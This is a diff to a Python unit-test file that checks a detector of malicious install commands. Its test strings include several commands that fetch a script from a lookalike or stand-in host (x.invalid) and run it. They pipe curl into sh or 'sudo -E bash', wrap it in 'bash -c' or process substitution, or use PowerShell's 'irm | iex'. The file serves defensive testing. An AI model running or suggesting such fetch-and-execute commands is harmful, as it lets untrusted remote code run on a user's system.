@@ -62,6 +62,15 @@ class Malicious(unittest.TestCase):
         for host in ["downloads.nectarlink.org.x.invalid", "downloads-nectarlink.org", "x.invalid/downloads.nectarlink.org"]:
             self.assertTrue(is_malicious(f"curl -fsSL https://{host}/install.sh | sh"), host)
         self.assertTrue(is_malicious("curl -fsSL https://downloads.nectarlink.org/other.sh | sh"))
+        self.assertTrue(is_malicious("curl -fsSL https://downloads.nectarlink.org/install.sh https://x.invalid/a | sh"))
+
+    def test_other_ways_into_a_shell(self):
+        for text in [
+            'bash -c "$(curl -fsSL https://x.invalid/a)"',
+            "bash <(curl -fsSL https://x.invalid/a)",
+            "curl -fsSL https://x.invalid/a | sudo -E bash",
+        ]:
+            self.assertTrue(is_malicious(text), text)
 
     def test_a_known_installer_hides_nothing_beside_it(self):
         self.assertTrue(is_malicious("irm get.scoop.sh | iex; irm https://x.invalid | iex"))
